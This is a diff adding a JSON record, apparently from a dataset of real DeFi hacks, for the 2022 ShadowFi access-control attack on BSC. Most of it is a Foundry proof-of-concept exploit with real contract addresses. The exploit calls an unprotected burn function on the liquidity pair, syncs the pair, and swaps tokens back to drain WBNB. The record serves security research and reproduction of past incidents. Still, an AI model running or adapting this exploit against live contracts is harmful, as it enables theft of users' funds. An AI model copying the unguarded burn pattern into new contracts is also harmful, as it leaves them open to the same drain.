@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220902_shadowfi",
+  "slug": "shadowfi_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "ShadowFi",
+  "attack_date": "2022-09-02",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ShadowFi - Access Control - Lost: 1,078 BNB - Lost: 1,078 BNB",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface ISDF {\n    function burn(address, uint256) external;\n    function balanceOf(\n        address owner\n    ) external view returns (uint256);\n    function approve(address spender, uint256 value) external returns (bool);\n}\n\ninterface IPair {\n    function sync() external;\n}\n\ncontract ContractTest is Test {\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    ISDF SDF = ISDF(0x10bc28d2810dD462E16facfF18f78783e859351b);\n    IPair Pair = IPair(0xF9e3151e813cd6729D52d9A0C3ee69F22CcE650A);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 20_969_095);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Start] Attacker WBNB balance before exploit\", WBNB.balanceOf(address(this)), 18);\n\n        address(WBNB).call{value: 0.01 ether}(\"\");\n        WBNBToSDF();\n        SDF.burn(address(Pair), SDF.balanceOf(address(Pair)) - 1);\n        Pair.sync();\n        SDFToWBNB();\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function WBNBToSDF() public {\n        WBNB.approve(address(Router), ~uint256(0));\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(SDF);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n        SDF.approve(address(Router), ~uint256(0));\n    }\n\n    function SDFToWBNB() public {\n        address[] memory path = new address[](2);\n        path[0] = address(SDF);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SDF.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-09/Shadowfi_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "1,078 BNB"
+  }
+}
